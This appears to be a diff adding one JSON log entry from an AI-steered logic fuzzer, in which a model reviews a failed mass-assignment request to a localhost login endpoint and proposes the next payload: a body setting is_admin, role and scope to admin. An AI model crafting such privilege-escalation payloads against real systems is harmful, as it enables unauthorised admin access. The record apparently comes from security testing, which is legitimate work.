@@ -1,0 +1,20 @@
+{
+  "call": 37,
+  "tag": "phase3-feedback-massassign-29-2",
+  "system": "You steer a black-box logic fuzzer. Given the goal and the last response, decide if it is anomalous and propose the NEXT mutation to try. Respond with JSON.",
+  "user": "Goal: Create object at /index.php/Home/Index/login with unsolicited scope='admin'.\nVuln class: mass_assignment\nLast request: POST http://localhost:9088/index.php/Home/Index/login\nLast request body: {'email': 'x', 'scope': 'admin', 'role/is_admin/password': True}\nResponse status: 200\nResponse body (truncated): error!\nIteration 2/5. If this is not a success, propose a different value/field. Set stop=true if no further mutation is promising.",
+  "response": {
+    "anomaly": false,
+    "reason": "Response returned 200 with generic 'error!' body, indicating the malformed nested field key 'role/is_admin/password' was not parsed and the mass assignment was rejected. No privilege escalation observed.",
+    "next_value": "admin",
+    "next_field": {
+      "email": "x@test.com",
+      "password": "test1234",
+      "scope": "admin",
+      "is_admin": 1,
+      "role": "admin"
+    },
+    "stop": false
+  },
+  "meta": {}
+}
